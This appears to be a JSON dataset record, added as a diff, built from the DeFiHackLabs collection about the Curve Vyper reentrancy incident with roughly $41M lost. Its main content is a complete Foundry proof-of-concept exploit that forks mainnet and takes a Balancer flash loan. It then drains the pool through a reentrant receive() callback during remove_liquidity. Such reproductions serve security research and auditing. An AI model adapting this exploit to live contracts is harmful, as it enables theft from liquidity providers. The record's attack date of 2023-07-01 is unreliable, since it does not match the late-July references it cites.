@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20230701_curveexp02",
+  "slug": "curveexp02_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Curve_exp02",
+  "attack_date": "2023-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0x8301ae4fc9c624d1d396cbdaa1ed877821d7c511#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~41M USD$\n// Attacker : https://etherscan.io/address/0xb752def3a1fded45d6c4b9f4a8f18e645b41b324\n// Attack Contract : https://etherscan.io/address/0x83e056ba00beae4d8aa83deb326a90a4e100d0c1\n// Vulnerable Contract : https://etherscan.io/address/0x8301ae4fc9c624d1d396cbdaa1ed877821d7c511\n// Attack Tx : https://etherscan.io/tx/0x2e7dc8b2fb7e25fd00ed9565dcc0ad4546363171d5e00f196d48103983ae477c\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x8301ae4fc9c624d1d396cbdaa1ed877821d7c511#code\n\n// @Analysis\n// Post-mortem : https://hackmd.io/@LlamaRisk/BJzSKHNjn\n// Twitter Guy : https://twitter.com/vyperlang/status/1685692973051498497\n\ninterface ICurve {\n    function exchange(\n        uint256 i,\n        uint256 j,\n        uint256 dx,\n        uint256 min_dy,\n        bool use_eth\n    ) external payable returns (uint256);\n\n    function add_liquidity(\n        uint256[2] memory amounts,\n        uint256 min_mint_amount,\n        bool use_eth\n    ) external payable returns (uint256);\n\n    function remove_liquidity(uint256 token_amount, uint256[2] memory min_amounts, bool use_eth) external;\n\n    function remove_liquidity_one_coin(uint256 token_amount, uint256 i, uint256 min_amount, bool use_eth) external;\n}\n\ncontract ContractTest is Test {\n    IWFTM WETH = IWFTM(payable(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2));\n    IERC20 CRV = IERC20(0xD533a949740bb3306d119CC777fa900bA034cd52);\n    IERC20 LP = IERC20(0xEd4064f376cB8d68F770FB1Ff088a3d0F3FF5c4d);\n    ICurve CurvePool = ICurve(0x8301AE4fc9c624d1D396cbDAa1ed877821D7C511);\n    IBalancerVault Balancer = IBalancerVault(0xBA12222222228d8Ba445958a75a0704d566BF2C8);\n    uint256 nonce;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 17_807_829);\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(CRV), \"CRV\");\n        vm.label(address(LP), \"LP\");\n        vm.label(address(CurvePool), \"CurvePool\");\n        vm.label(address(Balancer), \"Balancer\");\n    }\n\n    function testExploit() external {\n        deal(address(this), 0);\n        CRV.approve(address(CurvePool), type(uint256).max);\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(WETH);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = 10_000 ether;\n        bytes memory userData = \"\";\n        Balancer.flashLoan(address(this), tokens, amounts, userData);\n\n        emit log_named_decimal_uint(\n            \"Attacker WETH balance after exploit\", WETH.balanceOf(address(this)), WETH.decimals()\n        );\n    }\n\n    function receiveFlashLoan(\n        address[] memory tokens,\n        uint256[] memory amounts,\n        uint256[] memory feeAmounts,\n        bytes memory userData\n    ) external {\n        WETH.withdraw(WETH.balanceOf(address(this)));\n\n        for (uint256 i; i < 20; ++i) {\n            uint256[2] memory amount;\n            amount[0] = 400 ether;\n            amount[1] = 0;\n            CurvePool.add_liquidity{value: 400 ether}(amount, 0, true); // add liquidity\n\n            amount[0] = 0;\n            CurvePool.remove_liquidity(LP.balanceOf(address(this)), amount, true); // reentrancy enter point\n            nonce++;\n\n            CurvePool.remove_liquidity_one_coin(LP.balanceOf(address(this)), 0, 0, true); // remove liquidity to get eth\n            nonce++;\n\n            CurvePool.exchange(1, 0, CRV.balanceOf(address(this)), 0, true); // swap crv to eth\n            nonce++;\n        }\n\n        WETH.deposit{value: address(this).balance}();\n\n        WETH.transfer(address(Balancer), amounts[0] + feeAmounts[0]);\n    }\n\n    receive() external payable {\n        if (msg.sender == address(CurvePool) && nonce % 3 == 0) {\n            uint256[2] memory amount;\n            amount[0] = 400 ether;\n            amount[1] = 0;\n            CurvePool.add_liquidity{value: 400 ether}(amount, 0, true);\n            CurvePool.exchange{value: 500 ether}(0, 1, 500 ether, 0, true);\n        }\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-07/Curve_exp02.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://hackmd.io/@LlamaRisk/BJzSKHNjn",
+      "https://twitter.com/vyperlang/status/1685692973051498497"
+    ]
+  }
+}
